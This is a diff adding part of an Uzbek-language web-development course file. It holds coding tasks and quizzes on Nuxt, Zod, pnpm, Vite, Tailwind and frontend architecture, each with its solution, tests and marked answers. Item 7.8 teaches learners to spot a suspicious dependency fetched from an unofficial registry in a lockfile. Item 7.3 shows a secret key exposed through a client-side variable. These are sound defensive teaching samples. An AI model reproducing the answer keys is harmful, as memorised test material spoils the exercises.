+  const setLocale = v => { locale.value = v; localStorage.setItem('locale', v) }
+  return { locale, setLocale }
+}
+
+const cookies = {}   // brauzerdagi cookie’lar
+const first = await visit(setup, { cookies })
+first.state.setLocale('ru')
+const second = await visit(setup, { cookies })
+console.log('server HTML:', second.html, ' oxirida:', second.finalHtml)
+--- solution
+function setup() {
+  const locale = useCookie('locale', { default: () => 'uz', maxAge: 31_536_000, sameSite: 'lax' })
+  const setLocale = v => { locale.value = v }
+  return { locale, setLocale }
+}
+
+const cookies = {}
+const first = await visit(setup, { cookies })
+first.state.setLocale('ru')
+const second = await visit(setup, { cookies })
+console.log('server HTML:', second.html, ' oxirida:', second.finalHtml)
+--- tests
+const twice = async v => { localStorage.clear(); const cookies = {}; const a = await visit(setup, { cookies }); a.state.setLocale(v); return [a, await visit(setup, { cookies })] }
+test('birinchi kirishda — o‘zbekcha', async () => expect((await twice('ru'))[0].html).toContain('"uz"'))
+test('ikkinchi kirishda server darhol tanlangan tilda beradi', async () => expect((await twice('ru'))[1].html).toContain('"ru"'))
+test('miltillash yo‘q: HTML oxirigacha o‘zgarmaydi', async () => { const p = (await twice('en'))[1]; expect(p.finalHtml).toBe(p.html); expect(p.mismatch).toBe(false) })
+
+=== 6.14
+mode: code
+lang: js
+libs: nuxt, zod
+--- note
+<code>PATCH /api/tasks/:id</code>: login yo‘q — 401; tana sxemaga mos emas yoki begona maydon bor — 400; vazifa yo‘q yoki foydalanuvchi loyiha a’zosi emas — 404; <code>viewer</code> — 403; <code>version</code> eskirgan — 409. Aks holda yangilang, <code>version</code> ni oshiring va <code>internalNote</code> siz qaytaring.
+--- prelude
+const store = new Map()
+const taskRepo = { async find(id) { return store.get(id) ?? null }, async save(t) { store.set(t.id, t); return t } }
+const members = { p1: { ali: 'admin', vali: 'member', guzal: 'viewer' } }
+const projectRepo = { async memberRole(projectId, userId) { return members[projectId]?.[userId] ?? null } }
+--- starter
+import { z } from 'zod'
+
+const handler = defineEventHandler(async event => {
+  const body = await readBody(event)
+  const task = await taskRepo.find(getRouterParam(event, 'id'))
+  return taskRepo.save({ ...task, ...body })
+})
+--- solution
+import { z } from 'zod'
+
+const Body = z.strictObject({
+  title: z.string().trim().min(1).max(200).optional(),
+  status: z.enum(['todo', 'in_progress', 'done']).optional(),
+  version: z.number().int(),
+})
+
+const handler = defineEventHandler(async event => {
+  const { user } = await requireUserSession(event)
+  const { version, ...changes } = await readValidatedBody(event, Body.parse)
+
+  const task = await taskRepo.find(getRouterParam(event, 'id'))
+  const role = task && await projectRepo.memberRole(task.projectId, user.id)
+  if (!task || !role) throw createError({ statusCode: 404, statusMessage: 'Vazifa topilmadi' })
+  if (role === 'viewer') throw createError({ statusCode: 403, statusMessage: 'Faqat o‘qish huquqi bor' })
+  if (task.version !== version) throw createError({ statusCode: 409, statusMessage: 'Vazifa o‘zgargan, qayta yuklang' })
+
+  const { internalNote, ...saved } = await taskRepo.save({ ...task, ...changes, version: version + 1 })
+  return saved
+})
+--- tests
+beforeEach(() => { store.clear(); store.set('t1', { id: 't1', projectId: 'p1', title: 'Deploy', status: 'todo', version: 3, internalNote: 'sir' }); store.set('t9', { id: 't9', projectId: 'p9', title: 'Begona', status: 'todo', version: 1 }) })
+const patch = (id, body, user) => callApi(handler, { params: { id }, body, user: user && { id: user } })
+test('login’siz — 401', async () => expect((await patch('t1', { version: 3 })).status).toBe(401))
+test('begona maydon (projectId) — 400, hech narsa o‘zgarmaydi', async () => { expect((await patch('t1', { version: 3, projectId: 'p9' }, 'ali')).status).toBe(400); expect(store.get('t1').projectId).toBe('p1') })
+test('noto‘g‘ri status — 400', async () => expect((await patch('t1', { version: 3, status: 'arxiv' }, 'ali')).status).toBe(400))
+test('begona loyiha va yo‘q vazifa — bir xil 404', async () => { expect((await patch('t9', { version: 1 }, 'ali')).status).toBe(404); expect((await patch('t404', { version: 1 }, 'ali')).status).toBe(404) })
+test('viewer — 403', async () => expect((await patch('t1', { version: 3, status: 'done' }, 'guzal')).status).toBe(403))
+test('eskirgan versiya — 409', async () => { expect((await patch('t1', { version: 2, status: 'done' }, 'vali')).status).toBe(409); expect(store.get('t1').status).toBe('todo') })
+test('to‘g‘ri so‘rov — yangilangan vazifa, version + 1, ichki izohsiz', async () => { const r = await patch('t1', { version: 3, status: 'done' }, 'vali'); expect(r.status).toBe(200); expect(r.body).toEqual({ id: 't1', projectId: 'p1', title: 'Deploy', status: 'done', version: 4 }) })
+
+=== 7.1
+mode: quiz
+--- intro
+Yangi monorepo: `apps/web` (Nuxt), `apps/api` (NestJS), `packages/shared` (Zod sxemalar).
+--- pick
+Qaysi paket menejer eng mos?
++ pnpm :: Workspaces, qat’iy `node_modules` va himoya sozlamalari tayyor holda bor.
+- npm :: Workspaces unda ham bor, lekin bog‘liqliklar “yassi” o‘rnatiladi: e’lon qilinmagan paket ham bexosdan ishlab ketadi.
+- Yarn Classic (1.x) :: Faqat qo‘llab-quvvatlash rejimida, yangi loyiha uchun tanlanmaydi.
+--- many
+pnpm’ning qaysi xususiyatlari shu loyihada foyda beradi?
++ `workspace:*` — ichki paketga havola :: `packages/shared` o‘zgarsa, ikkala ilova ham darhol yangisini oladi.
++ E’lon qilinmagan (fantom) bog‘liqlik xato beradi :: Lokalda ishlab, serverda yiqiladigan holatlar kamayadi.
++ Umumiy global store: bir xil paket diskda bir marta :: O‘rnatish tezlashadi, joy tejaladi.
++ `minimumReleaseAge` va `allowBuilds` :: Yangi chiqqan zararli versiya va begona install skriptlaridan himoya.
+- TypeScript’ni o‘zi kompilyatsiya qiladi :: Buni `tsc`, Vite yoki SWC qiladi. pnpm faqat paketlarni boshqaradi.
+
+=== 7.2
+mode: quiz
+--- intro
+`package.json` da: `"zod": "^4.5.0"`.
+--- many
+Qaysi versiyalar o‘rnatilishi mumkin?
++ `4.5.3` :: Patch yangilanishi.
++ `4.6.7` :: `^` minor yangilanishga ham ruxsat beradi.
+- `5.0.0` :: Major o‘zgardi: `^` uni o‘tkazmaydi.
+- `4.4.9` :: 4.5.0 dan past.
+--- pick
+Lockfile’da `4.5.3` yozilgan. `pnpm install --frozen-lockfile` nimani o‘rnatadi?
++ Aynan `4.5.3` :: Diapazonga qaramaydi. Shuning uchun CI’da shu buyruq ishlatiladi.
+- Eng yangi `4.x` :: Bu `pnpm update` ning ishi.
+- Lockfile’ni yangilab, `4.6.7` ni :: `frozen` — “muzlatilgan”: lockfile o‘zgarmaydi.
+--- pick
+`package.json` o‘zgargan, lockfile esa yangilanmagan bo‘lsa-chi?
++ Buyruq xato bilan to‘xtaydi :: CI’da aynan shu kerak: kimdir lockfile’ni commit qilishni unutgan.
+- Jimgina yangi lockfile yozadi :: Oddiy `pnpm install` lokalda shunday qiladi, `--frozen-lockfile` esa yo‘q.
+- Eski versiyani o‘rnatib davom etadi :: Unda `package.json` bilan lockfile bir-biriga zid qolardi.
+
+=== 7.3
+mode: quiz
+--- intro
+Vite loyihasining `.env` fayli.
+--- line
+Qaysi qator xavfli?
+```sh
+VITE_API_URL=https://api.app.uz
+VITE_STRIPE_SECRET=sk_live_51H8xK2e
+VITE_SENTRY_DSN=https://ab12@o1.ingest.sentry.io/42
+```
++ 2 :: `VITE_` bilan boshlangan hamma narsa bundle’ga yoziladi: kalitni istalgan odam DevTools’da o‘qiydi.
+- 1 :: API manzili baribir Network panelida ko‘rinadi, u sir emas.
+- 3 :: DSN brauzer uchun mo‘ljallangan: u bilan faqat xato yuborish mumkin.
+--- order
+Kalit allaqachon production’da. Nima qilasiz?
+1. Kalitni Stripe panelida bekor qilib, yangisini chiqarish :: Birinchi ish — shu. Kodni tuzatish chiqib ketgan kalitni qaytarmaydi.
+2. Yangi kalitni faqat server muhitiga qo‘yish (`VITE_` siz)
+3. To‘lov so‘rovlarini server endpoint’iga ko‘chirish
+4. Stripe jurnalida begona amallar bor-yo‘qligini tekshirish
+
+=== 7.4
+mode: code
+lang: js
+--- note
+Tailwind faqat kod matnida to‘liq yozilgan klasslar uchun CSS yaratadi. Ishga tushiring: qaysi ranglar yo‘q? <code>textClass</code> ni uchala rang ham ishlaydigan qiling.
+--- prelude
+// Tailwind skaneri: loyiha matnidan klass nomlarini qidiradi. Kodni bajarmaydi!
+const tailwind = () => new Set((window.__data.source || '').replace(/\/\/.*$/gm, '').match(/(?<![\w-])text-(?:red|green|amber)-600(?![\w-])/g) || [])
+--- starter
+function textClass(color) {
+  return `text-${color}-600`
+}
+
+const css = tailwind()
+for (const color of ['red', 'green', 'amber'])
+  console.log(textClass(color), css.has(textClass(color)) ? '— CSS bor' : '— CSS yo‘q, rang chiqmaydi')
+--- solution
+const TEXT = { red: 'text-red-600', green: 'text-green-600', amber: 'text-amber-600' }
+
+function textClass(color) {
+  return TEXT[color]
+}
+
+const css = tailwind()
+for (const color of ['red', 'green', 'amber'])
+  console.log(textClass(color), css.has(textClass(color)) ? '— CSS bor' : '— CSS yo‘q, rang chiqmaydi')
+--- tests
+for (const c of ['red', 'green', 'amber']) test(`${c}: klass to‘g‘ri va CSS’i bor`, () => { expect(textClass(c)).toBe(`text-${c}-600`); if (!tailwind().has(textClass(c))) throw new Error('Tailwind bu klassni kod matnida to‘liq ko‘rmadi') })
+
+=== 7.5
+mode: code
+lang: vue
+libs: tailwind
+preview: yes
+--- note
+Kartalar telefonda 1 ustun, 768px dan boshlab 2 ustun, 1280px dan 4 ustun bo‘lsin, oraliq — 16px. Faqat Tailwind klasslari bilan. Testlar sahifani uch xil kenglikda o‘lchaydi.
+--- starter
+<!-- fayl: App.vue -->
+<template>
+  <div class="cards">
+    <article v-for="n in 8" :key="n" class="rounded-lg border border-slate-400 p-4">Karta {{ n }}</article>
+  </div>
+</template>
+--- solution
+<!-- fayl: App.vue -->
+<template>
+  <div class="cards grid grid-cols-1 gap-4 md:grid-cols-2 xl:grid-cols-4">
+    <article v-for="n in 8" :key="n" class="rounded-lg border border-slate-400 p-4">Karta {{ n }}</article>
+  </div>
+</template>
+--- tests
+const at = async w => { await viewport(w); await sleep(250); const c = [...document.querySelectorAll('#app .cards > article')].map(e => e.getBoundingClientRect()); return { cols: c.filter(r => Math.abs(r.top - c[0].top) < 2).length, gapX: c[1].left - c[0].right, gapY: c.find(r => r.top > c[0].top + 2)?.top - c[0].bottom } }
+test('400px: 1 ustun', async () => expect((await at(400)).cols).toBe(1))
+test('800px: 2 ustun', async () => expect((await at(800)).cols).toBe(2))
+test('1300px: 4 ustun', async () => expect((await at(1300)).cols).toBe(4))
+test('oraliq 16px', async () => { const r = await at(1300); expect(Math.round(r.gapX)).toBe(16); expect(Math.round(r.gapY)).toBe(16) })
+
+=== 7.6
+mode: code
+lang: js
+--- note
+Frontend <code>localhost:5173</code> da, API <code>localhost:3001</code> da. <code>/api</code> bilan boshlangan so‘rovlarni Vite orqali o‘tkazing: brauzer uchun hammasi bitta origin bo‘ladi, CORS kerak emas.
+--- prelude
+const defineConfig = c => c
+// Vite so‘rovni qayerga yuboradi (haqiqiysidek: kalit — prefiks yoki ^regex)
+function resolve(cfg, path) {
+  for (const [k, v] of Object.entries(cfg.server?.proxy || {})) {
+    if (!(k[0] === '^' ? new RegExp(k).test(path) : path.startsWith(k))) continue
+    const o = typeof v === 'string' ? { target: v } : v
+    return { url: new URL(o.rewrite ? o.rewrite(path) : path, o.target).href, changeOrigin: !!o.changeOrigin }
+  }
+  return { url: 'http://localhost:5173' + path }
+}
+--- starter
+export default defineConfig({
+  server: {
+    // proxy: …
+  },
+})
+--- solution
+export default defineConfig({
+  server: {
+    proxy: {
+      '/api': { target: 'http://localhost:3001', changeOrigin: true },
+    },
+  },
+})
+--- tests
+test('/api/tasks — API serveriga boradi, yo‘l o‘zgarmaydi', () => expect(resolve(__default, '/api/tasks?limit=5').url).toBe('http://localhost:3001/api/tasks?limit=5'))
+test('Host header’i ham almashadi (changeOrigin)', () => expect(resolve(__default, '/api/tasks').changeOrigin).toBe(true))
+test('oddiy sahifalar Vite’da qoladi', () => { expect(resolve(__default, '/').url).toBe('http://localhost:5173/'); expect(resolve(__default, '/assets/app.js').url).toBe('http://localhost:5173/assets/app.js') })
+
+=== 7.7
+mode: code
+lang: yaml
+--- note
+<code>pnpm-workspace.yaml</code> ga himoya sozlamalarini yozing: yangi versiyalar 3 kun kutsin (daqiqalarda), <code>@acme/*</code> paketlari bundan mustasno; build skripti faqat <code>esbuild</code> ga ruxsat; bog‘liqliklarning bog‘liqligi git yoki tarball’dan kelmasin.
+--- starter
+packages:
+  - 'apps/*'
+  - 'packages/*'
+
+# himoya sozlamalari
+--- solution
+packages:
+  - 'apps/*'
+  - 'packages/*'
+
+minimumReleaseAge: 4320            # 3 kun, daqiqalarda
+minimumReleaseAgeExclude:
+  - '@acme/*'
+allowBuilds:
+  esbuild: true
+blockExoticSubdeps: true
+--- tests
+test('yangi versiya 3 kun kutadi', () => { const v = config.minimumReleaseAge; if (v === 3 || v === 72) throw new Error('Birlik — daqiqa: 3 × 24 × 60'); expect(v).toBe(4320) })
+test('ichki paketlar kutmaydi', () => expect([].concat(config.minimumReleaseAgeExclude || [])).toContain('@acme/*'))
+test('build skripti faqat esbuild uchun', () => { const a = config.allowBuilds || {}; expect(Object.keys(a).filter(k => a[k] === true)).toEqual(['esbuild']) })
+test('git/tarball tranzitiv bog‘liqliklar taqiqlangan', () => expect(config.blockExoticSubdeps).toBe(true))
+test('packages ro‘yxati joyida', () => expect(config.packages).toEqual(['apps/*', 'packages/*']))
+
+=== 7.8
+mode: quiz
+--- intro
+Renovate PR’ida faqat `@vueuse/core` ning patch yangilanishi kutilgan. `pnpm-lock.yaml` diff’i esa bunday:
+--- line
+Shubhali qatorlarni toping.
+```diff
+-  '@vueuse/core@14.1.2':
++  '@vueuse/core@14.1.3':
+     dependencies:
+       '@vueuse/shared': 14.1.3
++      postinstall-helper: 1.0.0
++  'postinstall-helper@1.0.0':
++    resolution: {tarball: https://registry.npm-mirror.top/postinstall-helper-1.0.0.tgz}
+```
++ 5 :: Patch yangilanishida yangi, noma’lum bog‘liqlik paydo bo‘lgan.
++ 7 :: Paket rasmiy npm emas, boshqa registry’dan olinyapti.
+- 2 :: Bu — kutilgan patch yangilanishi.
+- 4 :: `@vueuse/shared` avvaldan bor, versiyasi birga yangilanadi.
+--- order
+Nima qilasiz?
+1. PR’ni merge qilmaslik va jamoani ogohlantirish
+2. Paketni tekshirish: `pnpm why`, npm sahifasi, chiqqan sanasi, muallifi, advisory’lar
+3. Shubha tasdiqlansa — versiyani bloklash va xabar berish
+4. Biror mashinada o‘rnatilgan bo‘lsa — undagi token va kalitlarni almashtirish
+
+=== 7.9
+mode: quiz
+--- intro
+Ota komponent `TaskCard` ichidagi `UiBadge` ning `.badge` elementi rangini faqat shu kartada o‘zgartirmoqchi.
+--- fill
+`<style scoped>` ichida selektorni yozing. :: .task-card … { background: var(--danger-bg) }
+= .task-card :deep(.badge) { background: var(--danger-bg) }
+- /::v-deep|>>>|\/deep\// :: Bu — Vue 2 davridagi yozuv, u olib tashlangan.
+* /:deep\(\s*\.badge\s*\)/ :: `scoped` uslub bola komponent ichiga kirmaydi. Uni o‘tkazadigan psevdo-klass bor.
+* /\.task-card\b/ :: Faqat shu kartada ishlashi uchun `.task-card` dan boshlang.
+--- pick
+Bundan yaxshiroq yo‘l qaysi?
++ `UiBadge` ga `variant` prop’i qo‘shish :: Ota komponent bolaning ichki tuzilmasiga bog‘lanib qolmaydi: `.badge` nomi o‘zgarsa ham hech narsa buzilmaydi.
+- `scoped` ni olib tashlash :: Unda uslub butun ilovadagi `.badge` larga tegadi.
+- `!important` qo‘shish :: Muammo ustuvorlikda emas: `scoped` selektor bolaga umuman yetib bormaydi.
+
+=== 7.10
+mode: quiz
+--- order
+Har merge request’da ishlaydigan tekshiruvlarni tezdan sekinga tartiblang.
+1. `pnpm install --frozen-lockfile` :: Busiz qolganlari ishlamaydi, lockfile mosligini ham tekshiradi.
+2. `pnpm lint` :: Soniyalar.
+3. `pnpm typecheck`
+4. `pnpm test` (unit)
+5. `pnpm build`
+6. E2E (Playwright) :: Daqiqalar: haqiqiy brauzer va tayyor build kerak.
+! Tez tekshiruv oldin tursa, xato bir daqiqada topiladi va qolgan qadamlarga vaqt ketmaydi.
+
+=== 7.11
+mode: code
+lang: html
+--- note
+Uchta blokka CSS yozing. (a) <code>.head</code>: nom chapda, belgi o‘ng chetda, bitta qatorda. (b) <code>.dash</code>: 260px menyu va qolgan joy — kontent. (c) <code>.cards</code>: ustunlar soni ekranga qarab o‘zi o‘zgarsin (kamida 240px), media query’siz. (b) va (c) da oraliq 16px.
+--- starter
+<header class="head"><h3>Hisobotni tayyorlash va rahbarga yuborish</h3><span class="badge">Muhim</span></header>
+<div class="dash"><nav>Menyu</nav><main>Kontent</main></div>
+<div class="cards"><article>1</article><article>2</article><article>3</article><article>4</article><article>5</article><article>6</article></div>
+
+<style>
+  .head { }
+  .dash { }
+  .cards { }
+
+  /* bezak — tegmang */
+  body { margin: 0; padding: 16px; font: 16px system-ui; display: grid; gap: 20px } h3 { margin: 0 }
+  .badge { background: #fde68a; color: #713f12; border-radius: 99px; padding: 2px 10px }
+  nav, main, article { background: #dbe7fe; color: #0f1b2d; border-radius: 10px; padding: 14px }
+</style>
+--- solution
+<header class="head"><h3>Hisobotni tayyorlash va rahbarga yuborish</h3><span class="badge">Muhim</span></header>
+<div class="dash"><nav>Menyu</nav><main>Kontent</main></div>
+<div class="cards"><article>1</article><article>2</article><article>3</article><article>4</article><article>5</article><article>6</article></div>
+
+<style>
+  .head { display: flex; align-items: center; justify-content: space-between; gap: 8px }
+  .dash { display: grid; grid-template-columns: 260px minmax(0, 1fr); gap: 16px }
+  .cards { display: grid; grid-template-columns: repeat(auto-fit, minmax(240px, 1fr)); gap: 16px }
+
+  /* bezak — tegmang */
+  body { margin: 0; padding: 16px; font: 16px system-ui; display: grid; gap: 20px } h3 { margin: 0 }
+  .badge { background: #fde68a; color: #713f12; border-radius: 99px; padding: 2px 10px }
+  nav, main, article { background: #dbe7fe; color: #0f1b2d; border-radius: 10px; padding: 14px }
+</style>
+--- tests
+const cols = () => { const r = [...document.querySelectorAll('.cards > article')].map(box); return r.filter(x => Math.abs(x.top - r[0].top) < 2).length }
+test('(a) belgi o‘ng chetda, nom bilan bitta qatorda', async () => { await viewport(700); const h = box('.head'), t = box('.head h3'), b = box('.badge'); expect(Math.abs(h.right - b.right)).toBeLessThan(2); expect(b.left).toBeGreaterThan(t.right - 1); expect(Math.abs((t.top + t.bottom) / 2 - (b.top + b.bottom) / 2)).toBeLessThan(6) })
+test('(b) menyu 260px, kontent — qolgan joy', async () => { await viewport(900); const n = box('nav'), m = box('main'), d = box('.dash'); expect(Math.round(n.width)).toBe(260); expect(Math.round(m.left - n.right)).toBe(16); expect(Math.abs(m.right - d.right)).toBeLessThan(2) })
+test('(c) 400px da 1 ustun, 800px da 3, 1200px da 4', async () => { await viewport(400); expect(cols()).toBe(1); await viewport(800); expect(cols()).toBe(3); await viewport(1200); expect(cols()).toBe(4) })
+test('(c) media query ishlatilmagan', () => expect(/@media/.test(source)).toBe(false))
+
+=== 8.1
+mode: quiz
+opts: Prerender (SSG) | SSR yoki CSR | SWR / ISR
+--- intro
+Uch sahifa uchun rendering strategiyasini tanlang.
+--- pick
+`/pricing` — narxlar oyda bir marta o‘zgaradi.
+= Prerender (SSG) :: SEO kerak, ma’lumot kam o‘zgaradi: tayyor HTML CDN’dan beriladi.
+~ SWR / ISR :: Ishlaydi, lekin oyda bir o‘zgaradigan sahifa uchun build’da tayyorlash oddiyroq.
+~ SSR yoki CSR :: Har so‘rovda bir xil HTML’ni qayta yig‘ish — bekor ketgan ish.
+--- pick
+`/app/projects/:id` — login ortidagi kanban.
+= SSR yoki CSR :: Har kimga o‘zi ko‘rinadi, SEO kerak emas. SSR birinchi ko‘rinishni tezlashtiradi, CSR oddiyroq.
+~ Prerender (SSG) :: Build paytida qaysi foydalanuvchi kirishini bilmaysiz.
+~ SWR / ISR :: Umumiy keshga tushsa, birovning doskasini boshqasi ko‘radi.
+--- pick
+`/blog/:slug` — har kuni yangi maqola.
+= SWR / ISR :: Tez, va yangi maqola deploy’siz paydo bo‘ladi.
+~ Prerender (SSG) :: Har maqola uchun qayta build va deploy kerak bo‘ladi.
+~ SSR yoki CSR :: SSR ishlaydi, lekin maqola har so‘rovda qayta yig‘iladi. CSR esa SEO’ga yomon.
+
+=== 8.2
+mode: quiz
+opts: UI kit | Domen | Konteyner
+--- intro
+Komponent qaysi darajaga tegishli?
+--- pick
+`UiDatePicker`
+= UI kit :: Loyiha haqida hech narsa bilmaydi: istalgan ilovada ishlaydi.
+--- pick
+`TaskCard`
+= Domen :: “Vazifa” nimaligini biladi, lekin ma’lumotni o‘zi yuklamaydi.
+~ UI kit :: Vazifaga bog‘langan: boshqa loyihaga ko‘chirib bo‘lmaydi.
+~ Konteyner :: Ma’lumotni props orqali oladi, o‘zi so‘rov yubormaydi.
+--- pick
+`pages/projects/[id].vue`
+= Konteyner :: Ma’lumotni yuklaydi, holatni boshqaradi, qolganlarga uzatadi.
+--- pick
+`ProjectMembersList` — `members` ni props orqali oladi.
+= Domen :: A’zo tipini ko‘rsatadi, lekin uni kim va qanday yuklaganini bilmaydi.
+~ Konteyner :: Agar a’zolarni o‘zi yuklaganida, konteyner bo‘lardi.
+--- pick
+`UiConfirmDialog`
+= UI kit :: Matn va tugmalar props’dan keladi, domen tushunchasi yo‘q.
+
+=== 8.3
+mode: quiz
+--- intro
+Loyiha fayl turi bo‘yicha tuzilgan: `components/` (80 fayl), `composables/` (25), `stores/` (8). Uni feature tuzilmasiga o‘tkazmoqchisiz.
+--- order
+Bosqichlarni tartiblang.
+1. Domenlarni aniqlash: tasks, projects, auth, comments
+2. Domenga bog‘liq bo‘lmagan komponentlarni `components/ui/` ga ajratish
+3. Bitta feature’ni ko‘chirish: `features/tasks/` va `index.ts` (ochiq API) :: Eng mustaqil yoki eng ko‘p o‘zgaradiganidan boshlang.
+4. Linter qoidasi: boshqa feature’ning ichki faylini import qilish taqiqlanadi
+5. Qolgan feature’larni sprint bo‘yicha bittadan ko‘chirish
+--- pick
+Nega hammasini bitta PR’da ko‘chirmaysiz?
++ 100 dan ortiq fayl o‘zgarsa, review ham, boshqa branch’lar bilan birlashtirish ham amalda mumkin emas :: Kichik qadamdan keyin testlar o‘tadi, xato bo‘lsa sababi aniq.
+- Nuxt bir vaqtda faqat bitta feature’ni qo‘llaydi :: Bunday cheklov yo‘q.
+- TypeScript katta ko‘chirishni kompilyatsiya qila olmaydi :: Qiladi. Muammo odamlarda va jarayonda.
+
+=== 8.4
+mode: quiz
+--- intro
+FSD qatlamlari pastdan yuqoriga: shared → entities → features → widgets → pages. `entities/task/ui/TaskCard.vue` ichida “Vazifani o‘zimga olish” tugmasi kerak, uning logikasi `features/task-assign` da.
+--- pick
+Nega `TaskCard` ichida `AssignButton` ni import qilib bo‘lmaydi?
++ Entity quyi qatlam: u yuqoridagi feature’ni bilmasligi kerak :: Aks holda feature entity’ga, entity feature’ga tayanadi: aylana hosil bo‘ladi.
+- Ikki fayl har xil papkada :: Papka muammo emas, import yo‘nalishi muhim.
+- Feature komponentini faqat bir marta ishlatish mumkin :: Bunday qoida yo‘q.
+--- pick
+To‘g‘ri yechim qaysi?
++ `TaskCard` ga `#actions` sloti qo‘shiladi, tugmani esa widget yoki page qo‘yadi :: Entity faqat “bu yerda amallar bo‘ladi” deydi. Qaysi amal ekanini yuqori qatlam hal qiladi.
+- `AssignButton` ni `entities/task` ga ko‘chirish :: Unda entity ichida biznes amali paydo bo‘ladi, keyingi tugmada yana o‘sha savol chiqadi.
+- `TaskCard` ni `features/` ga ko‘chirish :: Uni ishlatadigan boshqa feature’lar endi bir-birini import qilishga majbur bo‘ladi.
+
+=== 8.5
+mode: quiz
+opts: `plugins/api.ts` | `features/tasks/api.ts` | `features/tasks/composables/useTasks.ts` | Komponent
+--- intro
+30 joyda `$fetch('/api/…')` yozilgan, xatolar har joyda boshqacha ko‘rsatiladi. Qatlamlarga ajratamiz: har ish qayerda bo‘ladi?
+--- pick
+`baseURL`, `401` da login sahifasiga o‘tish, xatoni bitta shaklga keltirish.
+= `plugins/api.ts` :: Hamma so‘rovga tegishli narsa bir joyda: `$fetch.create({ baseURL, onResponseError })`.
+~ `features/tasks/api.ts` :: Unda har feature’da takrorlanadi.
+--- pick
+`listTasks(projectId)`, `createTask(input)` va javobni Zod bilan tekshirish.
+= `features/tasks/api.ts` :: Vazifalar endpoint’lari haqidagi hamma bilim shu yerda.
+~ Komponent :: Endpoint o‘zgarsa, 30 ta komponentni qidirasiz.
+--- pick
+Kesh kaliti, qayta yuklash, optimistic update.
+= `features/tasks/composables/useTasks.ts` :: Holat bilan ishlaydigan qatlam.
+~ `plugins/api.ts` :: Plagin vazifalar haqida hech narsa bilmasligi kerak.
+--- pick
+Ro‘yxatni chizish va tugma bosilganda amalni chaqirish.
+= Komponent :: Faqat `useTasks()` ni chaqiradi: na URL, na xato kodi.
+
+=== 8.6
+mode: quiz
+--- intro
+`moveTask` optimistic update qiladi. Ali va Vali bir vaqtda bitta vazifani turli ustunlarga sudradi.
+--- pick
+Himoya bo‘lmasa nima bo‘ladi?
++ Oxirgi yozuv qoladi, birinchi odam esa eskirgan holatni ko‘rib turadi :: Ali o‘z ekranida “Bajarildi” ni ko‘radi, bazada esa “Jarayonda”.
+- Server ikkalasini ham rad etadi :: Server versiyani tekshirmasa, to‘qnashuvni umuman bilmaydi.
+- Baza deadlock beradi :: Bitta qatorni ketma-ket yangilash deadlock emas.
+--- order
+To‘g‘ri yechimda qadamlar qanday ketadi?
+1. Mijoz vazifani ekranda darhol ko‘chiradi va `version` bilan so‘rov yuboradi
+2. Server `version` ni solishtiradi, mos kelmasa `409 Conflict` qaytaradi
+3. Mijoz ko‘chirishni orqaga qaytaradi
+4. Yangi holat qayta yuklanadi va foydalanuvchiga xabar chiqadi
+! Boshqalarning o‘zgarishi darhol ko‘rinishi kerak bo‘lsa, WebSocket yoki SSE qo‘shiladi. Versiya tekshiruvi baribir qoladi.
+
+=== 8.7
+mode: quiz
+--- intro
+Jamoa: 4 dasturchi. Mahsulot: Nuxt mijoz ilovasi, Nuxt admin panel, NestJS API. Zod sxemalar va UI kit ikki frontendda takrorlanyapti.
+--- pick
+Qaysi tuzilma mos?
++ pnpm workspaces monorepo :: Umumiy kod bitta joyda, o‘zgarish bitta PR’da hamma ilovaga tegadi.
+- Uchta alohida repo va npm’da umumiy paket :: Sxemadagi bitta maydon uchun: paketni chiqarish, versiyani oshirish, uchta PR.
+- Micro-frontend :: Bitta jamoa va umumiy reliz bor. Mustaqil deploy kerak emas, murakkabligi esa katta.
+--- many
+Qaysi papkalar bo‘ladi?
++ `apps/web`, `apps/admin`, `apps/api` :: Har ilova alohida deploy qilinadi.
++ `packages/shared` — Zod sxemalar va tiplar :: Frontend va backend bitta sxemadan foydalanadi.
++ `packages/ui` — UI kit (Nuxt layer) :: Ikki frontend bir xil komponentlarni oladi.
+- `packages/api-copy` — sxemalarning frontend nusxasi :: Aynan shu takrorlanishdan qutulmoqchi edik.
+
+=== 8.8
+mode: quiz
+opts: Tarafdor | Qarshi
+--- intro
+Rahbar 6 kishilik jamoaga “zamonaviy bo‘lsin” deb micro-frontend taklif qilyapti. Har dalil qaysi tomonga?
+--- pick
+Har qismni mustaqil deploy qilish mumkin.
+= Tarafdor :: Asosiy foydasi shu, lekin u jamoalar ko‘p bo‘lganda seziladi.
+--- pick
+Umumiy login, routing va dizayn tizimini qismlar orasida moslab turish kerak.
+= Qarshi :: Har bir umumiy narsa kelishuvga aylanadi.
+--- pick
+Bitta jamoa, bitta reliz jadvali.
+= Qarshi :: Micro-frontend tashkiliy muammoni hal qiladi. Bu yerda u yo‘q.
+--- pick
+Kutubxonalar bir necha marta yuklanishi mumkin.
+= Qarshi :: Vue har qismda takrorlansa, sahifa sekinlashadi.
+--- pick
+Qismlar turli texnologiyada yozilishi mumkin.
+= Tarafdor :: Eski kodni bosqichma-bosqich almashtirishda foydali. 6 kishi uchun esa ortiqcha yuk ham.
+--- pick
+Tavsiyangiz qaysi?
++ Modulli monolit (feature yoki FSD) va Nuxt Layers, qaror ADR’da :: “Jamoalar soni 3 dan oshsa, qayta ko‘ramiz” degan shart bilan.
+- Micro-frontend: keyin baribir kerak bo‘ladi :: Hozirgi 6 kishi bugundan uning narxini to‘laydi, foydasi esa bo‘lmasligi mumkin.
+- Qaror qilmaslik, har kim o‘zi bilganicha yozsin :: Chegarasiz monolit ham tez chigallashadi.
+
+=== 8.9
+mode: quiz
+--- intro
+`TaskPage.vue` — 950 qator: 4 ta `$fetch`, 18 ta `ref`, 3 ta modal, filtr holati `ref` da, drag-and-drop mantig‘i ham shu yerda.
+--- many
+Qaysi anti-patternlar bor?
++ “Xudo komponent”: hamma ish bitta faylda :: 950 qator va kamida to‘rt xil mas’uliyat.
++ Komponent ichida to‘g‘ridan-to‘g‘ri `$fetch` :: Yuklash mantig‘ini boshqa joyda ishlatib ham, alohida test qilib ham bo‘lmaydi.
++ Filtr URL’da emas, `ref` da :: Havolani ulashib bo‘lmaydi, “orqaga” tugmasi ishlamaydi.
+- `ref` ishlatilgani :: `ref` ning o‘zi yomon emas, soni ko‘pligi — belgi.
+- Bitta sahifada bir nechta modal borligi :: Modallar bo‘laveradi, faqat alohida komponentlarda.
+--- order
+Birinchi uch qadamni tartiblang.
+1. Yuklash va o‘zgartirishni `useProjectTasks` composable’ga chiqarish :: Eng katta foyda: qolgan qism ancha soddalashadi va uni test qilsa bo‘ladi.
+2. Filtrni `route.query` ga ko‘chirish
+3. Modallar va drag-and-drop’ni alohida komponentlarga ajratish
